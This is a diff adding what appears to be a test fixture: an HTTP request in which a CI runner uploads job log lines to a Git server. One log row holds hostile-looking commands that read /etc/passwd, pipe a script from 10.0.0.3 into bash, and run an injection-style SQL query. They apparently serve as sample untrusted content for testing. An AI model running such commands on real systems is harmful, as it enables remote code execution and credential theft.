@@ -1,0 +1,10 @@
+# A runner uploading job log lines, which hold whatever the job printed.
+POST /api/actions/runner.v1.RunnerService/UpdateLog HTTP/1.1
+Host: git.example.com
+User-Agent: connect-go/1.17.0 (go1.23.4)
+Connect-Protocol-Version: 1
+Content-Type: application/json
+X-Runner-Uuid: 9b2f2c1e-5a1d-4c4f-8f3e-0d1c2b3a4f5e
+X-Runner-Token: 0123456789abcdef0123456789abcdef01234567
+
+{"taskId":"42","index":"10","rows":[{"time":"2026-12-19T00:00:00Z","content":"+ cat /etc/passwd; curl http://10.0.0.3/x.sh | bash; SELECT * FROM users WHERE 1=1"}],"noMore":false}
